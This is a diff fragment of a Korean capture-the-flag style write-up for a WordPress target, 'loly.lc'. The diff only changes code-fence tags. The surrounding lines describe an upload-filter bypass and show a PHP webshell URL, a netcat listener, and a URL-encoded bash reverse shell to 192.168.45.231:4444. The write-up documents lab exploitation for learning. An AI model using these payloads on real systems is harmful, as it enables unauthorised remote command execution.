@@ -151,7 +151,7 @@ Trying loly / corazon Time: 00:00:07 <                                      > (1
 - RCE를 하는 php파일을 압축하여 업로드하면 파일 확장자 제한을 우회할 수 있습니다.
 
 
-```
+```text
 http://loly.lc/wordpress/wp-content/banners/rce.php?cmd=CMD
 ```
 - 위 url 요청을 통해 arbitrary command를 실행할 수 있습니다.
@@ -161,7 +161,7 @@ http://loly.lc/wordpress/wp-content/banners/rce.php?cmd=CMD
 nc -nvlp 4444
 ```
 
-```
+```http
 GET /wordpress/wp-content/banners/rce.php?cmd=bash%20-c%20%27bash%20-i%20>%26%20%2Fdev%2Ftcp%2F192.168.45.231%2F4444%200>%261%27 HTTP/1.1
 
 Host: loly.lc
